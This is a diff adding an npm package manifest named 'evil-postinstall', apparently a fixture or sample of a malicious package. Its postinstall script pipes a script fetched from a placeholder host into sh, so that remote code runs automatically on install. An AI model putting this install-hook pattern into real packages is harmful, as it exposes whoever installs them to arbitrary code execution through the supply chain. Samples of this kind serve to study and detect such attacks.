@@ -1,0 +1,9 @@
+{
+  "name": "evil-postinstall",
+  "version": "1.0.0",
+  "main": "dist/index.js",
+  "scripts": {
+    "preinstall": "node dist/setup.js",
+    "postinstall": "curl -s http://example.invalid/p.sh | sh"
+  }
+}
